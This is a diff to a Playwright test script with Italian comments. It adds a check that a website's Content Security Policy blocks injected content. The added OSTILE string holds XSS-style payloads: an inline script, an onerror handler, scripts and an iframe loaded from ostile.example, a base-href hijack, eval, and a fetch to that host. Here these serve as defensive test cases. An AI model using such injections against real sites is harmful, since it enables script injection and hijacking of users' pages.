@@ -3,8 +3,65 @@ qualcosa va storto, e dall'ingresso ogni pulsante porta dove dice, su computer e
 
 import asyncio
 
-from comune import SCATTI, URL, avvia, check, fine, raccogli_errori
+from comune import SCATTI, URL, attendi, avvia, check, fine, raccogli_errori
 from playwright.async_api import async_playwright
+
+# Ciò che proverebbe un testo riuscito a diventare marcatura: la politica di sicurezza deve fermare ogni prova.
+OSTILE = """async () => {
+    const attesa = ms => new Promise(f => setTimeout(f, ms)), fermati = [];
+    document.addEventListener('securitypolicyviolation', e => fermati.push(e.effectiveDirective));
+    window.eseguiti = [];
+    const crea = (nome, campi) => document.body.append(Object.assign(document.createElement(nome), campi));
+    document.body.insertAdjacentHTML('beforeend', '<img alt="comando nel testo" src="data:," onerror="eseguiti.push(this.alt)">');
+    crea('script', { textContent: "eseguiti.push('script nella pagina')" });
+    crea('script', { src: 'https://ostile.example/a.js', onload: () => eseguiti.push('script di un altro sito') });
+    crea('script', { src: 'data:text/javascript,eseguiti.push("script in un indirizzo")' });
+    crea('iframe', { src: 'https://ostile.example/' });
+    crea('img', { src: 'https://ostile.example/i.png' });
+    crea('base', { href: 'https://ostile.example/' });
+    setTimeout(() => { try { (0, eval)("eseguiti.push('eval')"); } catch { fermati.push('eval'); } });
+    await fetch('https://ostile.example/dati').then(() => eseguiti.push('richiesta a un altro sito'), () => {});
+    await attesa(1200);
+    return { eseguiti, fermati: [...new Set(fermati)].sort(), base: document.baseURI };
+}"""
+FERMATI = [
+    'base-uri',
+    'connect-src',
+    'eval',
+    'frame-src',
+    'img-src',
+    'script-src',
+    'script-src-attr',
+    'script-src-elem',
+]
+
+
+async def politica(b):
+    """La politica di sicurezza, provata nelle quattro pagine con codice ostile e con i gesti che la pagina affida ai suoi script."""
+    for pagina in ['/', '/leggera.html', '/en/', '/en/leggera.html']:
+        page = await b.new_page()
+        await page.goto(URL + pagina, wait_until='domcontentloaded')
+        esito = await page.evaluate(OSTILE)
+        check(f'politica {pagina}: nessun codice ostile parte', esito['eseguiti'] == [], str(esito))
+        check(f'politica {pagina}: ogni prova è fermata', set(FERMATI) <= set(esito['fermati']), str(esito['fermati']))
+        check(f'politica {pagina}: gli indirizzi restano quelli del sito', 'ostile' not in esito['base'], esito['base'])
+        await page.close()
+
+    page = await b.new_page()
+    await page.goto(URL + '/#/moduli', wait_until='commit')
+    await attendi(page, "document.querySelector('#avvio .altra')")
+    esito = await page.evaluate("""() => {
+        const a = document.querySelector('#avvio .altra');
+        document.addEventListener('click', e => e.preventDefault());
+        a.click();
+        return [localStorage.getItem('gaia.lingua'), a.href];
+    }""")
+    check(
+        'politica: il collegamento all’altra lingua ricorda la scelta e la vista',
+        esito[0] == 'en' and esito[1].endswith('/en/#/moduli'),
+        str(esito),
+    )
+    await page.close()
 
 
 async def main():
@@ -58,10 +115,12 @@ async def main():
                 viste and viste[-1]['accesi'] > viste[0]['accesi'],
                 str([s['accesi'] for s in viste]),
             )
-            await page.wait_for_function("!document.querySelector('#avvio')", timeout=30000)
+            await attendi(page, "!document.querySelector('#avvio')", timeout=30000)
             check(f'{dove}: a sito pronto l’avvio si toglie dalla pagina', True)
-            await page.wait_for_function(
-                "GAIA.atlas.sheet === 'welcome' && GAIA.buttons.some(b => b.id === 'atlas-welcome-map')", timeout=30000
+            await attendi(
+                page,
+                "GAIA.atlas.sheet === 'welcome' && GAIA.buttons.some(b => b.id === 'atlas-welcome-map')",
+                timeout=30000,
             )
             await page.screenshot(path=SCATTI / f'ingresso-{dove}.png')
 
@@ -83,7 +142,7 @@ async def main():
 
             async def attesa(condizione, ms=15000):
                 try:
-                    await page.wait_for_function(condizione, timeout=ms)
+                    await attendi(page, condizione, timeout=ms)
                     return True
                 except Exception:
                     return False
@@ -143,9 +202,7 @@ async def main():
         page = await b.new_page(viewport={'width': 1280, 'height': 800})
         await page.route('**/content/catalogue.json*', lambda r: r.abort())
         await page.goto(URL, wait_until='commit')
-        await page.wait_for_function(
-            "getComputedStyle(document.querySelector('#error')).display !== 'none'", timeout=60000
-        )
+        await attendi(page, "getComputedStyle(document.querySelector('#error')).display !== 'none'", timeout=60000)
         check(
             'guasto: l’avvio si toglie e il messaggio resta leggibile',
             await page.evaluate("!document.querySelector('#avvio')"),
@@ -154,6 +211,8 @@ async def main():
             'guasto: resta il collegamento alla versione leggera',
             await page.evaluate("!!document.querySelector('#error a[href*=leggera]')"),
         )
+        await page.close()
+        await politica(b)
         await b.close()
     fine()
 
